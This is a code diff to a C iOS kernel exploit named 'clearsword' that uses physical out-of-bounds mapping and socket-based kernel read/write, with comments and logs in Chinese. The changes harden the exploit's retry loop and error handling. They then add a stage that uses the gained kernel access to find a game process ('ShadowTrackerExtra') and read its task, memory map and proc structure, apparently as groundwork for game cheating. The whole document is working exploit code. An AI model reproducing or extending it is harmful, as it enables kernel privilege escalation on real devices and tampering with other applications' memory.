@@ -5,14 +5,21 @@
 #include <pthread.h>
 #include <stdlib.h>
 #include <string.h>
+#include <unistd.h>
 
 #include "free_thread.h"
 #include "kmem.h"
 #include "krw.h"
 #include "phys_oob.h"
+#include "proc_walk.h"
 #include "socket.h"
 #include "surface.h"
 #include "utils.h"
+
+/* 目标游戏进程名关键字（sysctl 枚举时做子串匹配） */
+#ifndef GAME_PROC_HINT
+#define GAME_PROC_HINT "ShadowTrackerExtra"
+#endif
 
 offsets_t g_offsets;
 pe_context_t g_ctx;
@@ -72,7 +79,13 @@ kern_return_t pe_v1(void) {
     // 2 pages since first one is "in bounds" and the second one will be replaced with
     // a non-contiguous page in the race (hopefully)
     uint64_t contiguous_mapping_size = 2 * vm_page_size;
-    initialize_physical_read_write(contiguous_mapping_size);
+    kern_return_t init_kr = initialize_physical_read_write(contiguous_mapping_size);
+    if (init_kr != KERN_SUCCESS) {
+        LOG_ERR("pe_v1: 物理连续映射建立失败: %s (%d)", mach_error_string(init_kr), init_kr);
+        free(read_buffer);
+        free(write_buffer);
+        return init_kr;
+    }
 
     // commenting this out since it's only for A18
 
@@ -93,7 +106,16 @@ kern_return_t pe_v1(void) {
     uint64_t target_inp_gencnt_list[MAX_SOCKETS_COUNT] = {0};  // generation count of this instance, every inpcb gets a generation number
     size_t target_inp_gencnt_count = 0;
 
-    while (true) {
+    int max_rounds = g_ctx.oob_max_attempts > 0 ? g_ctx.oob_max_attempts : 3;
+    for (int round = 0; round < max_rounds; round++) {
+        g_ctx.oob_attempts = round + 1;
+        if (!KRW_ALIVE()) {
+            LOG_ERR("pe_v1: KRW 已失效，停止物理 OOB 重试");
+            free(read_buffer);
+            free(write_buffer);
+            return KERN_FAILURE;
+        }
+        LOG_K("pe_v1: 第 %d/%d 轮物理 OOB 尝试", round + 1, max_rounds);
         // again, only for A18
         /*
         if (g_ctx.is_a18_devices) {
@@ -178,6 +200,11 @@ kern_return_t pe_v1(void) {
             // NOTE:
             // fix mach_vm_map err on free thread, we'd try to map outside memory object
             while (seeking_offset <= search_mapping_size - contiguous_mapping_size) {  // contiguous_mapping_size
+                if (!KRW_ALIVE() ||
+                    atomic_load_explicit(&g_ctx.shared->give_up, memory_order_acquire)) {
+                    LOG_K("pe_v1: 物理 OOB 已被判定不可用，跳出扫描");
+                    break;
+                }
                 // memory_object -> memory entry at search_mapping_address (VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR)
                 // oob_size -> 0xf00, oob_offset -> 0x100
                 kr = physical_oob_read_mo(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer);
@@ -225,6 +252,17 @@ kern_return_t pe_v1(void) {
 
         if (success) {
             break;
+        }
+
+        /* 本轮没成功：如果物理 OOB 已被判死，就别再重来一轮了 */
+        if (!KRW_ALIVE() ||
+            atomic_load_explicit(&g_ctx.shared->give_up, memory_order_acquire)) {
+            LOG_K("pe_v1: 物理 OOB 判定不可用（kr=%llu 失败 %llu 次），停止重试",
+                  (unsigned long long)atomic_load_explicit(&g_ctx.shared->last_kr, memory_order_relaxed),
+                  (unsigned long long)atomic_load_explicit(&g_ctx.shared->fail_count, memory_order_relaxed));
+            free(read_buffer);
+            free(write_buffer);
+            return KERN_FAILURE;
         }
     }
 
@@ -286,7 +324,10 @@ kern_return_t pe(void) {
     g_ctx.kernel_slide = kernel_base - 0xfffffff007004000;
 
     // real cleanup
-    krw_sockets_leak_forever();
+    if (!krw_sockets_leak_forever()) {
+        LOG_ERR("socket KRW 引用计数加固失败，后续读写不可靠");
+        return KERN_FAILURE;
+    }
     return KERN_SUCCESS;
 }
 
@@ -297,6 +338,8 @@ int clearsword_run(void) {
 
     memset(&g_offsets, 0, sizeof(g_offsets));
     memset(&g_ctx, 0, sizeof(g_ctx));
+    kwr_reset_fault();
+    g_ctx.oob_max_attempts = 3;
     // 2 pages
     g_ctx.target_file_size = vm_page_size * 2;
     g_ctx.oob_offset = 0x100;
@@ -337,12 +380,54 @@ int clearsword_run(void) {
 
     // NOTE:
     // This is not part of the original exploit
-    uint64_t self_proc = find_self_proc();
-    LOG("self_proc: %#llx", self_proc);
-    uint64_t self_task = task_from_proc(self_proc);
-    LOG("self_task: %#llx", self_task);
-    uint64_t self_pmap = pmap_from_task(self_task);
-    LOG("self_pmap: %#llx", self_pmap);
+    /* ===== 物理 OOB 阶段结束，socket KRW 已永久加固，后续全部走指针追踪 ===== */
+    g_ctx.krw_ready = true;
+    LOG_K("krw_ready=1，物理 OOB 不再是必需路径");
+
+    uint64_t self_proc = proc_find_self();
+    LOG_K("self_proc: %#llx", (unsigned long long)self_proc);
+    g_ctx.self_proc = self_proc;
+    if (!self_proc) {
+        LOG_ERR("拿不到 self_proc，停止");
+        ret = -1;
+        goto cleanup;
+    }
+
+    uint64_t self_task = proc_task(self_proc);
+    LOG_K("self_task: %#llx", (unsigned long long)self_task);
+    g_ctx.self_task = self_task;
+    if (!self_task) {
+        LOG_ERR("拿不到 self_task，停止");
+        ret = -1;
+        goto cleanup;
+    }
+
+    if (!proc_probe_layout(self_proc, getpid())) {
+        LOG_ERR("proc 结构布局探测失败（p_pid / p_list 不可用）");
+        ret = -1;
+        goto cleanup;
+    }
+
+    /* ===== 找目标游戏进程（纯 socket KRW，不碰物理地址） ===== */
+    {
+        int game_pid = proc_pid_from_sysctl(GAME_PROC_HINT);
+        if (game_pid > 0) {
+            uint64_t game_task = proc_task_for_pid(game_pid);
+            LOG_K("game: pid=%d proc=%#llx task=%#llx",
+                  game_pid,
+                  (unsigned long long)g_ctx.target_proc,
+                  (unsigned long long)game_task);
+            if (game_task) {
+                uint64_t game_map = early_kread64(game_task + g_ctx.offsets.task_map);
+                LOG_K("game: task->map = %#llx", (unsigned long long)game_map);
+                proc_dump(g_ctx.target_proc);
+            } else {
+                LOG_ERR("拿到了游戏 pid 但取不到 task");
+            }
+        } else {
+            LOG_ERR("sysctl 没找到目标进程 '%s'（游戏没在跑？）", GAME_PROC_HINT);
+        }
+    }
 
 cleanup:
     free(g_ctx.shared);
